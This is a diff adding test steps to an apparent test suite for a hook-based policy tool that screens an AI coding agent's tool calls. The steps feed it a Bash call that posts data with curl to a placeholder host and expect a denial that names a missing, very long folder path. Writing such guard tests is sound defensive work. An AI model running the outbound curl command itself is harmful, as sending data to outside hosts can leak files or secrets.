@@ -105,3 +105,15 @@ steps:
     run: ["{{polispec}}", "hook", "pretool", "--harness", "claude"]
     stdin: '{"hook_event_name":"PreToolUse","session_id":"ghost","cwd":"{{files}}/plain","tool_name":"Bash","tool_input":{"command":"curl -d hello https://example.invalid/collect"}}'
     expect: { exit: 0, stdout_excludes: ["deny"] }
+  - name: add-a-missing-folder-with-a-long-path
+    run: ["sh", "-c", "ruby {{tree}}/smoke/portable/sed-inplace 's|^  policy: paths/vault.yml$|  policy: paths/vault.yml\\n- id: ghost\\n  kind: directory\\n  path: {{files}}/LongMissingxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx/Far\\n  status: live\\n  policy: paths/vault.yml|' '{{ledger}}' && echo added"]
+    expect: { exit: 0, stdout_includes: ["added"] }
+    stop: true
+  - name: send-with-a-long-missing-folder-states-the-reason-first
+    run: ["{{polispec}}", "hook", "pretool", "--harness", "claude"]
+    stdin: '{"hook_event_name":"PreToolUse","session_id":"long","cwd":"{{files}}/plain","tool_name":"Bash","tool_input":{"command":"curl -d hello https://example.invalid/collect"}}'
+    expect: { exit: 0, stdout_includes: ["deny", "does not exist: closed folder {{files}}/LongMissingxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx/Far", "its owner creates the folder or removes the entry)"] }
+  - name: result-with-a-long-missing-folder
+    run: ["{{polispec}}", "hook", "posttool", "--harness", "claude"]
+    stdin: '{"hook_event_name":"PostToolUse","session_id":"long","cwd":"{{files}}/plain","tool_name":"mcp__notes__get","tool_input":{},"tool_response":{"content":[{"type":"text","text":"an ordinary note with nothing of interest in it"}]}}'
+    expect: { exit: 0, stdout_includes: ["entry ghost does not exist", "removes the entry. The folder is {{files}}/LongMissingxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx/Far."] }
